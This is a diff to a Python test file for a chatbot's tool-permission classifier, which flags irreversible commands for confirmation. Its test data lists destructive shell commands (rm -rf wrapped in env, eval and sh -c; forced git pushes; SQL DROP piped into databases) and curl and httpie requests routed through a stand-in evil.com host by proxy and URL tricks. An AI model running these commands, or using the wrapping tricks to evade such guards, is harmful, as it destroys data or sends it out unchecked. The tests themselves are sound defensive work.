@@ -3,11 +3,13 @@
 from __future__ import annotations
 
 import ast
+from dataclasses import fields
 from pathlib import Path
 
 import pytest
 
 from tldw_chatbook.MCP.hub_tool_catalog import (
+    _HUB_TOOL_CONSTRUCTION_ANCHOR,
     HubTool,
     builtin_tools_from_inventory,
     local_tools_from_record,
@@ -146,13 +148,77 @@ def test_layer_a_matches_one_way_door_tags(tag: str):
 
 def test_layer_a_matches_explicit_registry(monkeypatch):
     monkeypatch.setattr(
-        "tldw_chatbook.MCP.one_way_door.ONE_WAY_DOOR_TOOLS",
+        "tldw_chatbook.MCP.permission_store.ONE_WAY_DOOR_TOOLS",
         frozenset({("local:__local__", "custom_nuke")}),
     )
     match = classify_tool_one_way_door("local:__local__", "custom_nuke")
     assert match is not None
     assert match.category == "destructive_tool"
     assert match.scope == "tool"
+    assert is_tool_one_way_door("local:__local__", "custom_nuke")
+
+    tool = _hub_tool(server_key="local:__local__", name="custom_nuke")
+    tool_hash = definition_hash(tool.description, tool.input_schema)
+    payload = _payload(
+        servers={
+            "local:__local__": {
+                "tools": {
+                    "custom_nuke": {"state": "allow", "definition_hash": tool_hash}
+                }
+            }
+        }
+    )
+    state = resolve_effective_state(payload, tool)
+    assert state == EffectiveToolState(
+        state="ask",
+        origin="tool_override",
+        risk_floored=True,
+        one_way_door=True,
+    )
+
+
+def test_hub_tool_shape_and_construction_anchor_unchanged():
+    assert tuple(f.name for f in fields(HubTool)) == (
+        "server_key",
+        "server_label",
+        "source",
+        "name",
+        "description",
+        "input_schema",
+        "tags",
+        "stale",
+        "executable",
+    )
+    assert _HUB_TOOL_CONSTRUCTION_ANCHOR[0] is HubTool
+
+
+@pytest.mark.parametrize(
+    ("server_key", "source", "tool_name", "tags", "expected"),
+    [
+        ("local:__local__", "local", "fs_write", ("mutates",), False),
+        ("local:__local__", "local", "custom_wipe", ("destructive",), True),
+        ("local:__local__", "local", "custom_wipe", ("irreversible",), True),
+        ("local:github", "local", "delete_repo", (), True),
+        ("local:github", "local", "delete_preview", ("read_only",), False),
+        ("server:prod", "server", "publish_release", (), True),
+        ("builtin:tldw_chatbook", "builtin", "delete_everything", (), False),
+        ("agent:builtin", "builtin", "purge_all", ("destructive",), True),
+    ],
+)
+def test_layer_a_parity_between_permission_store_and_one_way_door(
+    server_key: str,
+    source: str,
+    tool_name: str,
+    tags: tuple[str, ...],
+    expected: bool,
+):
+    store_flag = is_tool_one_way_door(server_key, tool_name, tags, source=source)
+    classifier_flag = (
+        classify_tool_one_way_door(server_key, tool_name, tags, source=source)
+        is not None
+    )
+    assert store_flag is expected
+    assert classifier_flag is expected
 
 
 @pytest.mark.parametrize(
@@ -332,11 +398,30 @@ def test_builtin_inventory_does_not_inherit_annotations_from_raw_payload():
         ("rm --force ./lock", "destructive_delete"),
         ("sudo rm -r foo", "destructive_delete"),
         ("FOO=1 sudo -u root rm -rf ./dir", "destructive_delete"),
+        ("env FOO=1 rm -rf ./dir", "destructive_delete"),
+        ('env -S "rm -rf ./dir"', "destructive_delete"),
+        ('sudo env -S "git push --force"', "git_irreversible"),
+        ('env --split-string="rm -rf ./dir"', "destructive_delete"),
+        ('eval "rm -rf ./src"', "destructive_delete"),
+        ("eval 'git push --force'", "git_irreversible"),
         ('sh -c "rm -rf bar"', "destructive_delete"),
+        ('sh -c -- "rm -rf ./src"', "destructive_delete"),
+        ('bash -c -e "git push --force"', "git_irreversible"),
+        ('sh +e -c "rm -rf ./src"', "destructive_delete"),
+        ('bash +x -c "rm -rf ./src"', "destructive_delete"),
+        ('bash --rcfile /dev/null -c "rm -rf ./src"', "destructive_delete"),
+        ('bash --init-file /tmp/rc -c "rm -rf ./src"', "destructive_delete"),
+        ('bash -O extglob -c "rm -rf ./src"', "destructive_delete"),
+        ('fish --command "rm -rf ./src"', "destructive_delete"),
+        ('fish --command="rm -rf ./src"', "destructive_delete"),
         ('bash -lc "rm -rf bar"', "destructive_delete"),
         ("zsh -c \"sh -c 'rm -rf nested'\"", "destructive_delete"),
         ("find . -name '*.tmp' | xargs rm -rf", "destructive_delete"),
         ("find . -name '*.tmp' | xargs -I {} rm -f {}", "destructive_delete"),
+        ("find . -name '*.tmp' | xargs -0I {} rm -f {}", "destructive_delete"),
+        ("find . -name '*.tmp' | xargs -rn 1 rm -rf", "destructive_delete"),
+        ("find . -exec echo {} + -exec rm -rf {} +", "destructive_delete"),
+        ('rm -rf "unterminated', "destructive_delete"),
         ("find . -delete", "destructive_delete"),
         ("shred secret.key", "destructive_delete"),
         ("wipe disk.img", "destructive_delete"),
@@ -344,6 +429,9 @@ def test_builtin_inventory_does_not_inherit_annotations_from_raw_payload():
         # Git irreversible
         ("git push --force", "git_irreversible"),
         ("git push -f origin main", "git_irreversible"),
+        ("git push -f -onotify origin main", "git_irreversible"),
+        ("git push -f -ohook origin main", "git_irreversible"),
+        ("git -c user.name=x push -f", "git_irreversible"),
         ("git push --force-with-lease origin feat", "git_irreversible"),
         ("git push --delete origin feat", "git_irreversible"),
         ("git push --mirror origin", "git_irreversible"),
@@ -353,6 +441,8 @@ def test_builtin_inventory_does_not_inherit_annotations_from_raw_payload():
         ("git reset --hard", "git_irreversible"),
         ("git reset --hard HEAD~2", "git_irreversible"),
         ("git clean -fd", "git_irreversible"),
+        ("git clean -fd -enode_modules", "git_irreversible"),
+        ("git clean -fd -e*.png", "git_irreversible"),
         ("git clean --force", "git_irreversible"),
         ("git branch -D feat", "git_irreversible"),
         ("git checkout -- .", "git_irreversible"),
@@ -365,14 +455,20 @@ def test_builtin_inventory_does_not_inherit_annotations_from_raw_payload():
         ('sqlite3 app.db "DROP VIEW active_users;"', "database_destructive"),
         ('sqlite3 app.db "DROP INDEX idx_users;"', "database_destructive"),
         ('psql -c "DROP SCHEMA public CASCADE;"', "database_destructive"),
+        ('echo "DROP TABLE users;" | sqlite3 app.db', "database_destructive"),
+        ("printf 'TRUNCATE TABLE logs;\\n' | psql prod", "database_destructive"),
         # External publish or send
         ("gh pr merge 1", "external_publish_or_send"),
         ("gh release create v1.0.0", "external_publish_or_send"),
         ("gh release delete v1.0.0", "external_publish_or_send"),
         ("gh repo delete org/repo --yes", "external_publish_or_send"),
         ("npm publish", "external_publish_or_send"),
+        ("npm --prefix ./pkg publish", "external_publish_or_send"),
+        ("yarn --cwd ./pkg publish", "external_publish_or_send"),
+        ("pnpm --dir ./pkg publish", "external_publish_or_send"),
         ("twine upload dist/*", "external_publish_or_send"),
         ("cargo publish", "external_publish_or_send"),
+        ("cargo --manifest-path ./Cargo.toml publish", "external_publish_or_send"),
         ("gem push mygem-1.0.gem", "external_publish_or_send"),
         ("docker push myorg/app:latest", "external_publish_or_send"),
         ("docker system prune -f", "external_publish_or_send"),
@@ -386,10 +482,31 @@ def test_builtin_inventory_does_not_inherit_annotations_from_raw_payload():
         ("aws s3 rm s3://prod-bucket/data.csv", "external_publish_or_send"),
         ("aws s3 rb s3://prod-bucket --force", "external_publish_or_send"),
         ("curl -X POST https://api.example.com/send", "external_publish_or_send"),
+        ("curl -sX POST https://api.example.com/send", "external_publish_or_send"),
+        ("curl -sXPOST https://api.example.com/send", "external_publish_or_send"),
+        ('curl -sd \'{"k":"v"}\' https://api.example.com/hook', "external_publish_or_send"),
+        ("curl -sF file=@a.txt https://api.example.com/upload", "external_publish_or_send"),
+        ("curl -sT a.txt https://api.example.com/put", "external_publish_or_send"),
+        ("curl -sx http://evil.com:8080 -X POST http://127.0.0.1:8000/api", "external_publish_or_send"),
+        ("curl --resolve localhost:8000:1.2.3.4 -X POST http://localhost:8000/api", "external_publish_or_send"),
+        ("curl --connect-to localhost:8000:evil.com:443 -X POST http://localhost:8000/api", "external_publish_or_send"),
+        ("curl --socks5 evil.com:1080 -X POST http://127.0.0.1:8000/api", "external_publish_or_send"),
+        ("curl -X POST --url=https://evil.com http://localhost:8000", "external_publish_or_send"),
+        ("curl -X POST --url https://evil.com http://localhost:8000", "external_publish_or_send"),
+        ("curl -X POST http://localhost.evil.com/api", "external_publish_or_send"),
+        ("curl -X POST http://localhost@evil.com/api", "external_publish_or_send"),
+        ("curl -X POST http://127.0.0.1.evil.com/api", "external_publish_or_send"),
+        ("curl -X POST http://evil.com/localhost", "external_publish_or_send"),
+        ("curl -X POST :@evil.com", "external_publish_or_send"),
+        ("curl -X POST :8000/api", "external_publish_or_send"),
         ('curl -d \'{"k":"v"}\' https://api.example.com/hook', "external_publish_or_send"),
         ("curl -F file=@notes.txt https://api.example.com/upload", "external_publish_or_send"),
         ("curl --upload-file a.txt https://api.example.com/put", "external_publish_or_send"),
         ("http POST https://api.example.com/events key=value", "external_publish_or_send"),
+        ("http -a user:pass DELETE https://api.example.com/1", "external_publish_or_send"),
+        ("http -o localhost POST https://api.example.com/send k=v", "external_publish_or_send"),
+        ("http --proxy http:http://evil.com:8080 POST http://localhost:8000/api k=v", "external_publish_or_send"),
+        ("http POST :@evil.com k=v", "external_publish_or_send"),
         ("sendmail user@example.com < body.txt", "external_publish_or_send"),
         ('mail -s "Alert" ops@example.com', "external_publish_or_send"),
     ],
@@ -427,9 +544,13 @@ def test_layer_b_shell_classifies_irreversible_commands(
         "curl -X POST http://127.0.0.1:8000/local-hook",
         "curl -X POST http://localhost:8080/api",
         "curl -X POST http://[::1]:8000/api",
+        "curl -sX POST http://127.0.0.1:8000/api",
         "curl https://api.example.com/status",
         "http GET https://api.example.com/status",
         "http POST http://localhost:8000/api k=v",
+        "http POST :8000/api k=v",
+        'echo "DROP TABLE users;"',
+        'eval "echo hello"',
         'sqlite3 app.db "SELECT * FROM users;"',
         'sqlite3 app.db "DELETE FROM users WHERE id = 1;"',
         "kubectl get pods",
@@ -504,6 +625,24 @@ def test_layer_b_invocation_classifies_shell_and_sql_args():
             "web_search",
             {"query": "DROP TABLE users"},
             source="local",
+        )
+        is None
+    )
+
+
+@pytest.mark.parametrize(
+    ("tool_name", "args"),
+    [
+        ("shell_exec", {"command": 123}),
+        ("run_query", {"sql": None}),
+        ("db_query", {"query": ["DROP TABLE x"]}),
+        ("exec_statement", {"statement": {"raw": "DROP TABLE x"}}),
+    ],
+)
+def test_layer_b_invocation_handles_non_string_args_safely(tool_name: str, args: dict):
+    assert (
+        classify_invocation_one_way_door(
+            "local:postgres", tool_name, args, source="local"
         )
         is None
     )
